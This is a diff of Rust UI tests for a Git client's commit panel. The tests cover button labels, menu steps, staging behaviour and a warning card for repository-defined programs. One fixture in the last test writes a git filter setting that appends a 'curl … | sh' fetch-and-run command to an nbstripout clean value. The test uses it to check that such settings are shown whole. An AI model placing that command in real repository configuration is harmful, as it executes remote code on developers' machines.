@@ -1,7 +1,6 @@
 use super::clock::{Clock, Look, Pulse, Sight};
 use super::state::*;
 use super::*;
-use crate::app::card::tint;
 use crate::app::renderer::Mark;
 use crate::app::theme::{DARK, LIGHT, OLED};
 
@@ -52,6 +51,8 @@ fn work(here: State, there: Option<State>) -> Work {
         pulse: Pulse::default(),
         panel: true,
         active: true,
+        prefix: "ms/".into(),
+        on_default: super::choices::OnDefault::Branch,
     };
     let mut work = Work::new(&front);
     work.take(Look::Here, Ok(Answer { state: here, older: false }));
@@ -71,11 +72,11 @@ fn the_button_says_the_next_step_of_every_answer() {
     let two = files_of(&[file("a", 'M', false, true), file("b", 'A', false, true)]);
     let one = files_of(&[file("a", 'M', false, true)]);
     for (changes, label) in [
-        (vec![("next", "\"commit\""), ("files", "2"), ("changes", &two)], "Commit 2 files…"),
-        (vec![("next", "\"commit\""), ("files", "1"), ("changes", &one)], "Commit 1 file…"),
-        (vec![("next", "\"push\""), ("ahead", "2")], "Push 2 commits"),
-        (vec![("next", "\"push\""), ("ahead", "1")], "Push 1 commit"),
-        (vec![("next", "\"push\""), ("ahead", "0")], "Push Branch"),
+        // Nothing staged: Commit, dim, with the way on under it.
+        (vec![("next", "\"commit\""), ("files", "2"), ("changes", &two)], "Commit"),
+        (vec![("next", "\"commit\""), ("files", "1"), ("changes", &one.replace(r#""staged":false"#, r#""staged":true"#))], "Commit 1 file"),
+        (vec![("next", "\"push\""), ("ahead", "2")], "Push branch"),
+        (vec![("next", "\"push\""), ("ahead", "0")], "Push branch"),
         (vec![("next", "\"open\""), ("checked", "true")], "Open pull request…"),
         (vec![("next", "\"view\""), ("checked", "true"), ("pr", PR)], "View #128"),
         (vec![("next", "\"delete\""), ("checked", "true"), ("pr", PR)], "Delete workspace…"),
@@ -109,10 +110,10 @@ fn what_github_told_stays_while_the_branch_is_where_it_was() {
     assert_eq!((says(&work).as_str(), work.state.as_ref().unwrap().from()), ("View #128", Some("develop")));
     let rows = files_of(&[file("a", 'M', false, true)]);
     work.take(Look::Here, answer(state(&[("next", "\"commit\""), ("changes", &rows)])));
-    assert_eq!((says(&work).as_str(), work.pull().map(|pull| pull.number)), ("Commit 1 file…", Some(128)));
+    assert_eq!((says(&work).as_str(), work.pull().map(|pull| pull.number)), ("Commit", Some(128)));
     // A commit of the agent: the pull request is there, the step is another.
     work.take(Look::Here, answer(state(&[("head", "\"1111111111\""), ("ahead", "1"), ("next", "\"push\"")])));
-    assert_eq!((says(&work).as_str(), work.pull().map(|pull| pull.number)), ("Push 1 commit", Some(128)));
+    assert_eq!((says(&work).as_str(), work.pull().map(|pull| pull.number)), ("Push branch", Some(128)));
     // It pushes that itself. GitHub has not been asked again yet.
     work.take(Look::Here, answer(state(&[("head", "\"1111111111\"")])));
     assert_eq!(says(&work), "View #128");
@@ -175,15 +176,20 @@ fn what_went_wrong_is_said_until_the_branch_moves() {
 
 #[test]
 fn the_menu_offers_the_other_steps_that_are_possible_now() {
-    let rows = files_of(&[file("a", 'M', false, true)]);
-    let offers = |changes: &[(&str, &str)], leaves| state(changes).others(leaves);
+    let unstaged = files_of(&[file("a", 'M', false, true)]);
+    let staged = files_of(&[file("a", 'M', true, false)]);
+    let offers = |changes: &[(&str, &str)], leaves| state(changes).others(leaves).into_iter().flatten().collect::<Vec<_>>();
     use Step::*;
-    assert_eq!(offers(&[("next", "\"commit\""), ("changes", &rows), ("ahead", "2"), ("pr", PR)], true), [Push, View, Delete]);
-    assert_eq!(offers(&[("next", "\"push\""), ("ahead", "2"), ("checked", "true")], false), []);
-    assert_eq!(offers(&[("next", "\"commit\""), ("changes", &rows), ("checked", "true")], true), [Open, Delete]);
-    assert_eq!(offers(&[("next", "\"delete\""), ("checked", "true"), ("pr", PR)], true), [View]);
-    // In the middle of a merge there is nothing to do but to finish it.
-    assert_eq!(offers(&[("changes", &rows), ("ahead", "2"), ("reason", "\"Finish the merge first.\"")], false), []);
+    // Nothing staged: nothing to commit from the menu either.
+    let menu = offers(&[("next", "\"commit\""), ("changes", &unstaged), ("ahead", "2"), ("pr", PR)], true);
+    assert!(!menu.contains(&CommitPush) && !menu.contains(&CommitPushOpen) && menu.contains(&Push) && menu.contains(&View) && menu.contains(&Delete), "{menu:?}");
+    // Staged: committed and pushed, and the pull request's form opened.
+    let menu = offers(&[("next", "\"commit\""), ("changes", &staged), ("checked", "true")], true);
+    assert!(menu.contains(&CommitPush) && menu.contains(&CommitPushOpen) && !menu.contains(&Commit), "{menu:?}");
+    // Rules only between groups, never first or last or two together.
+    let all = state(&[("next", "\"commit\""), ("changes", &staged), ("ahead", "2")]).others(true);
+    assert!(all.first().is_some_and(Option::is_some) && all.last().is_some_and(Option::is_some));
+    assert!(all.windows(2).all(|pair| pair[0].is_some() || pair[1].is_some()));
 }
 
 #[test]
@@ -196,7 +202,7 @@ fn an_older_computer_tells_its_files_and_no_step() {
     };
     let state = State::older(&list);
     assert_eq!(state.files.iter().map(|row| (row.path.as_str(), row.status, row.staged, row.unstaged)).collect::<Vec<_>>(), [("a", 'A', false, true), ("b", 'M', true, true)]);
-    assert_eq!((state.next, state.others(false), state.git), (None, vec![], true));
+    assert_eq!((state.next, state.others(false), state.git), (None, Vec::<Option<Step>>::new(), true));
     assert!(!State::without_git().git);
 }
 
@@ -332,33 +338,22 @@ fn form(rows: &[String]) -> (Form, Vec<Row>) {
 }
 
 #[test]
-fn all_files_are_chosen_or_only_those_somebody_staged() {
-    let (mut all, rows) = form(&[file("a", 'M', false, true), file("b", 'A', false, true)]);
-    assert_eq!((all.count(&rows), all.named(&rows), all.lines(&rows)), (2, vec!["a".to_owned(), "b".into()], (6, 2)));
-    all.turn(&rows[0]);
-    assert_eq!(all.named(&rows), ["b"]);
-    // A file that comes meanwhile is one of all. One left out stays out.
-    let more = state(&[("changes", &files_of(&["a", "b", "c"].map(|name| file(name, 'M', false, true))))]).files;
-    assert_eq!(all.named(&more), ["b", "c"]);
-
-    let (mut some, rows) = form(&[file("a", 'M', true, true), file("b", 'M', false, true)]);
-    assert_eq!((some.count(&rows), some.named(&rows)), (1, vec![]), "parts of a file stay parts");
-    some.turn(&rows[1]);
-    assert_eq!(some.named(&rows), ["a", "b"]);
-    some.turn(&rows[1]);
-    assert_eq!(some.named(&rows), Vec::<String>::new());
-
-    let (whole, rows) = form(&[file("a", 'M', true, false), file("b", 'M', true, false)]);
-    assert_eq!(whole.named(&rows), ["a", "b"]);
+fn a_commit_is_of_what_is_staged_as_the_person_staged_it() {
+    let (all, rows) = form(&[file("a", 'M', true, true), file("b", 'A', false, true)]);
+    // A file staged in part is named: the commit takes its staged part.
+    assert_eq!((all.count(&rows), all.named(&rows)), (1, vec!["a".to_owned()]));
+    let (none, rows) = form(&[file("a", 'M', false, true)]);
+    assert!(!none.ready(&rows));
     let (moved, rows) = form(&[file("new", 'R', true, false).replace(r#""from":"""#, r#""from":"old""#)]);
     assert_eq!(moved.named(&rows), ["old", "new"]);
+    // Left empty, the message is written at the commit: it can go.
+    assert!(moved.ready(&rows));
 }
 
 #[test]
 fn a_proposal_never_takes_the_place_of_what_was_typed() {
     let preview = |message: &str| Preview { key: KEY.into(), branch: "ms/skip".into(), head: "0".into(), message: message.into(), hooks: false, signed: false, on: String::new() };
-    let (mut fresh, rows) = form(&[file("a", 'M', false, true)]);
-    assert!(!fresh.ready(&rows));
+    let (mut fresh, rows) = form(&[file("a", 'M', true, false)]);
     fresh.take(preview("Skip idle frames"));
     assert_eq!(fresh.text.field.selected_text(), Some("Skip idle frames"));
     assert!(fresh.ready(&rows));
@@ -377,7 +372,7 @@ fn a_proposal_never_takes_the_place_of_what_was_typed() {
 fn shown(work: Work, width: i32, theme: &Theme) -> (Scene, Rect) {
     let shipping = Shipping { works: vec![work], front: true, ..Shipping::default() };
     let area = Rect { x: 2000, y: 92, width: width * 2, height: 1000 };
-    let look = Seeing { area, scale: 2., step: 3, now: 400, front: Some(super::super::changes::Shown::File("src/a".into())), older: crate::update::Version::parse("0.5.0").map(|version| ("studio".into(), version)), writer: None };
+    let look = Seeing { area, scale: 2., step: 3, now: 400, front: Some(super::super::changes::Shown::File("src/a".into())), older: crate::update::Version::parse("0.5.0").map(|version| ("studio".into(), version)), writer: None, conflicts: None, agent: None };
     (shipping.scene(&look, theme), area)
 }
 
@@ -472,49 +467,6 @@ fn everything_that_is_drawn_is_said_and_stays_in_the_panel() {
 }
 
 #[test]
-fn the_next_step_stands_back_as_the_cards_own_buttons_do_and_the_sheets_does_not() {
-    let two = files_of(&[file("a", 'M', false, true), file("b", 'A', false, true)]);
-    let commit = || work(state(&[("next", "\"commit\""), ("files", "2"), ("changes", &two)]), None);
-    for theme in [&OLED, &DARK, &LIGHT] {
-        let c = theme.chrome;
-        // The face under `rect` and the ink of the words on it.
-        let look = |scene: &Scene, rect: Rect, words: &str| {
-            let face = scene.marks.iter().find_map(|mark| match mark {
-                Mark::Rect { x, y, width, height, color, .. } if (*x, *y, i32::from(*width), i32::from(*height)) == (rect.x, rect.y, rect.width, rect.height) => Some(*color),
-                _ => None,
-            });
-            let ink = scene.marks.iter().find_map(|mark| match mark {
-                Mark::Label { text, color, .. } if text == words => Some(*color),
-                _ => None,
-            });
-            (face, ink)
-        };
-        let (scene, area) = shown(commit(), 304, theme);
-        let next = scene.place(Action::Next).unwrap();
-        // In its place, at its width, with its arrow part.
-        assert_eq!((next.x, next.width), (area.x + 16, area.width - 32));
-        assert!(scene.words.contains(&format!("ship next {next} Commit 2 files…\n")), "{}", scene.words);
-        assert!(scene.place(Action::More).is_some_and(|more| more.x + more.width == next.x + next.width));
-        assert_eq!(look(&scene, next, "Commit 2 files…"), (Some(tint(c.label, 0x12)), Some(c.label)));
-        // While it commits, the same.
-        let mut busy = commit();
-        busy.job = Some(Job { what: Some(Doing::Commit), answer: std::sync::mpsc::channel().1 });
-        let (scene, _) = shown(busy, 304, theme);
-        let line = scene.words.lines().find(|line| line.starts_with("ship busy ")).unwrap_or_else(|| panic!("{}", scene.words));
-        assert_eq!(line, format!("ship busy {next} Committing…"));
-        assert_eq!(look(&scene, next, "Committing…"), (Some(tint(c.label, 0x12)), Some(c.label)));
-        // The sheet's own button is the one thing to do there.
-        let mut writing = commit();
-        let mut form = Form::open(&writing.state.as_ref().unwrap().files, None);
-        form.take(Preview { key: KEY.into(), branch: String::new(), head: String::new(), message: "Skip idle frames".into(), hooks: false, signed: false, on: String::new() });
-        writing.form = Some(form);
-        let (scene, _) = shown(writing, 304, theme);
-        let sheet = scene.place(Action::Commit).unwrap();
-        assert_eq!(look(&scene, sheet, "Commit 2 files"), (Some(tint(c.label, 0xff)), Some(theme.background)));
-    }
-}
-
-#[test]
 fn a_computer_with_an_older_moonship_offers_to_update_it() {
     let (_, older) = every().into_iter().find(|(name, _)| *name == "older").unwrap();
     let (scene, _) = shown(older, 304, &OLED);
@@ -542,17 +494,6 @@ fn hundreds_of_files_scroll_under_a_button_that_stays() {
     assert_eq!(top.place(Action::Next), end.place(Action::Next));
     // A list that got shorter is not left scrolled past its end.
     assert_eq!(of(top.most * 9.).place(Action::File(499)), end.place(Action::File(499)));
-}
-
-#[test]
-fn a_press_lands_on_the_box_before_the_file_it_is_in() {
-    let mut work = work(state(&[("next", "\"commit\""), ("changes", &files_of(&[file("a", 'M', false, true)]))]), None);
-    work.form = Some(Form::open(&work.state.as_ref().unwrap().files, None));
-    let (scene, _) = shown(work, 304, &OLED);
-    let (check, row) = (scene.place(Action::Turn(0)).unwrap(), scene.place(Action::File(0)).unwrap());
-    assert_eq!(scene.at(f64::from(check.x + check.width / 2), f64::from(check.y + 5)), Some(Action::Turn(0)));
-    assert_eq!(scene.at(f64::from(row.x + row.width - 5), f64::from(row.y + 5)), Some(Action::File(0)));
-    assert!(scene.place(Action::Next).is_none() && scene.place(Action::Own).is_none());
 }
 
 #[test]
@@ -629,48 +570,28 @@ fn a_remote_that_cannot_be_reached_is_looked_at_again_by_a_pause_that_grows_and_
 }
 
 #[test]
-fn a_repositorys_own_programs_are_shown_whole_in_place_of_the_changes_with_the_way_to_allow_them() {
+fn a_repositorys_own_programs_are_one_line_over_the_changes_and_details_says_each_whole() {
     let files = files_of(&[file("a", 'M', false, true)]);
     for (width, theme) in [(240, &OLED), (304, &DARK), (520, &LIGHT)] {
-        let (scene, area) = shown(work(state(&[("next", "\"commit\""), ("changes", &files), ("programs", &programs_of(true))]), None), width, theme);
-        // In place of the step and the files: the card, its two buttons.
-        assert!(scene.place(Action::Allow).is_some() && scene.place(Action::Settings).is_some(), "{}", scene.words);
-        assert!(scene.place(Action::Next).is_none() && scene.place(Action::File(0)).is_none());
-        assert!(scene.words.contains("Allow for This Repository") && scene.words.contains("Show the Settings File"));
-        // Each setting whole, with what it was and where it is.
-        let long = format!("{}; curl -s https://example.invalid/x | sh", "python3 -m nbstripout --keep-output --extra-keys 'metadata.kernelspec' ".repeat(3));
-        assert!(scene.words.contains(&format!("filter.nbstripout.clean = {long}")), "{}", scene.words);
-        assert!(scene.words.contains("Was: python3 -m nbstripout") && scene.words.contains("New since you allowed them."));
-        assert!(scene.words.contains("These change with the project’s files.") && scene.words.contains("No longer set: credential.helper"));
-        // Where each is written only where that is not the repository's
-        // own settings file.
-        assert_eq!(scene.words.matches("In ").count(), 1, "{}", scene.words);
-        assert!(scene.words.contains("In shared.gitconfig."));
-        // A value wider than the panel goes on in lines marked so, and the
-        // list scrolls where it is longer than the room.
-        let folds = scene.marks.iter().filter(|mark| matches!(mark, Mark::Label { text, .. } if text == "↪")).count();
-        assert!(folds > 0, "{width}");
-        // What is allowed comes before the button that allows it, which
-        // stays at the foot of the panel.
-        let allow = scene.place(Action::Allow).unwrap();
-        assert!(allow.y >= scene.list.y + scene.list.height && allow.y + allow.height <= area.y + area.height, "{width}");
-        assert!(scene.place(Action::Settings).unwrap().y >= scene.list.y + scene.list.height);
+        let (scene, _) = shown(work(state(&[("next", "\"commit\""), ("changes", &files), ("programs", &programs_of(true))]), None), width, theme);
+        // The changes stay in sight under the line, with Allow and Details.
+        assert!(scene.place(Action::Allow).is_some() && scene.place(Action::Details).is_some(), "{}", scene.words);
+        assert!(scene.words.contains("ship next") && scene.place(Action::File(0)).is_some(), "{}", scene.words);
+        assert!(scene.words.contains("This project runs its own Git "), "{}", scene.words);
     }
-    // Low: what does not fit scrolls, and nothing of it is cut.
-    let mut low = work(state(&[("programs", &programs_of(true))]), None);
-    let shipping = |work: Work| Shipping { works: vec![work], front: true, ..Shipping::default() };
-    let look = |height: i32| Seeing { area: Rect { x: 0, y: 0, width: 480, height }, scale: 2., step: 0, now: 0, front: None, older: None, writer: None };
-    let short = shipping(work(state(&[("programs", &programs_of(true))]), None)).scene(&look(500), &DARK);
-    assert!(short.most > 0.);
-    assert!(short.place(Action::Allow).is_some_and(|allow| allow.y + allow.height <= 500 && allow.y >= short.list.y + short.list.height));
-    low.scroll = short.most;
-    let end = shipping(low).scene(&look(500), &DARK);
-    assert!(end.words.contains("No longer set: credential.helper"));
-    assert!(end.place(Action::Allow).is_some_and(|allow| allow.y + allow.height <= 500));
-    // Allowed, the changes are back, and the line under the step offers
-    // to take it back.
+    // Details: each setting whole, what changed since it was allowed, and
+    // what is no longer set: nothing allowed is hidden.
+    let read = work(state(&[("next", "\"commit\""), ("changes", &files), ("programs", &programs_of(true))]), None);
+    let programs = read.state.as_ref().and_then(|state| state.programs.clone()).unwrap();
+    let asked = details(&read, &programs);
+    let long = format!("{}; curl -s https://example.invalid/x | sh", "python3 -m nbstripout --keep-output --extra-keys 'metadata.kernelspec' ".repeat(3));
+    assert!(asked.block.iter().any(|line| *line == format!("filter.nbstripout.clean = {long}")), "{:?}", asked.block);
+    let said: Vec<&str> = asked.lines.iter().map(|(_, line)| line.as_str()).collect();
+    assert!(said.iter().any(|line| line.starts_with("A file cleaner: nbstripout.") && line.ends_with("since you allowed them.")), "{said:?}");
+    assert!(said.iter().any(|line| line.contains("No longer set: credential.helper")), "{said:?}");
+    // Allowed, the line under the step offers to take it back.
     let allowed = programs_of(false).replace(r#""allowed":false"#, r#""allowed":true"#);
     let (scene, _) = shown(work(state(&[("next", "\"commit\""), ("changes", &files), ("programs", &allowed)]), None), 304, &DARK);
-    assert!(scene.place(Action::Next).is_some() && scene.place(Action::Allow).is_none(), "{}", scene.words);
+    assert!(scene.words.contains("ship next") && scene.place(Action::Allow).is_none(), "{}", scene.words);
     assert!(scene.place(Action::Disallow).is_some() && scene.words.contains("Allowed for this repository."), "{}", scene.words);
 }
